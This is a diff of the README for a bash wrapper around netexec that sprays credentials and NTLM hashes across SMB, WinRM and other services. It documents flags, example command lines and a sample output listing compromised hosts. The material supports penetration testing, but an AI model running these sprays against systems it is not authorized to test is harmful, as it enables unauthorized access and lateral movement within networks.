@@ -14,8 +14,15 @@ Simple bash script to spray known credentials against multiple services with [ne
 | `--both-auth` | Tries **domain auth AND local auth** on every target — great for password attacks and lateral movement when you don't know if the credential is a domain or local account |
 | `-H <hash>` | **NTLM hash / pass-the-hash** spraying (`LM:NTLM` or plain NTLM) |
 | `-d <domain>` | Domain for authentication |
-| `--nxc-args "..."` | Pass **any** netexec flag straight through (e.g. `--aesKey`, `--kdcHost`, `-k`, `--share`, `--port`, `--ufail-limit` ...) so the wrapper is never missing a flag again |
+| `--nxc-args "..."` | Pass **any** netexec flag straight through (e.g. `--aesKey`, `--kdcHost`, `-k`, `--port`, `--ufail-limit` ...) so the wrapper is never missing a flag again |
 | `--stop-on-success` | Stops the whole spray after the first valid hit — less noise, less lockout risk |
+
+Beyond the flags, the output is cleaned up for real engagements:
+
+- **colored output** (auto-disabled when piped/redirected or when [`NO_COLOR`](https://no-color.org) is set — logs stay clean)
+- **progress counters** — every attempt is labelled `[i/N]` and shows its auth mode
+- **hit summary** — at the end (or on `Ctrl-C`) every hit is collected in one place
+- **exit codes you can script against** — `0` if at least one valid credential was found, `1` otherwise
 
 Everything the original tool does is unchanged — the fork only adds options.
 
@@ -49,7 +56,7 @@ nxcspray all 10.1.45.200 -u e.hills -p 'Il0vemyj0b2025!'
 ```
 nxcspray all targets.txt -u svc_backup -p 'Passw0rd!' --both-auth -d corp.local
 ```
-Each target is hit twice — once as a domain login, once against the local SAM — and every attempt is labelled `[domain auth]` or `[local auth]` so you can see exactly where the credential worked.
+Each target is hit twice — once as a domain login, once against the local SAM — and every attempt is labelled `[domain auth]` / `[local auth]` so you can see exactly where the credential worked.
 
 ### Local admin / lateral movement with a hash
 ```
@@ -76,6 +83,35 @@ nxcspray smb targets.txt -u users.txt -p passwords.txt --both-auth
 ```
 nxcspray all targets.txt -u bob -p 'Passw0rd!' --both-auth --stop-on-success
 ```
+
+## Output example
+
+Every attempt shows its progress and auth mode, and the run ends with a summary you can paste straight into your report:
+```
+└─$ nxcspray smb,winrm targets.txt -u localadmin -p 'Passw0rd!' --both-auth
+
+[+] Spraying protocol: smb (2 target(s) x 2 mode(s) = 4 attempt(s))
+    -> [1/2] 10.10.10.10 [domain auth]
+    -> [1/2] 10.10.10.10 [local auth]
+    -> [2/2] 10.10.10.20 [domain auth]
+SMB         10.10.10.20    445    HOST02    [+] HOST02\localadmin:Passw0rd! (Pwn3d!)
+[+] HIT on 10.10.10.20 via smb (domain auth)
+    ...
+
+================ nxcspray summary ================
+  attempts : 8
+  hits      : 4
+  smb    10.10.10.20          localadmin      (domain auth)
+  smb    10.10.10.20          localadmin      (local auth)
+  winrm  10.10.10.20          localadmin      (domain auth)
+  winrm  10.10.10.20          localadmin      (local auth)
+===================================================
+```
+
+Notes:
+- Piping works: `nxcspray ... | tee evidence.log` — colors are stripped automatically so your log file stays clean (or set `NO_COLOR` yourself, per [no-color.org](https://no-color.org)).
+- A hit is a netexec `[+]` status line. If you add enumeration flags via `--nxc-args` (e.g. `--sam`, `--shares`), those also print `[+]` lines and will be counted — keep sprays and enumeration as separate commands for clean results.
+- Targets can be an IP, hostname, CIDR, comma-separated list, or a file (one per line; CRLF tolerated).
 
 ## Protocol support notes
 
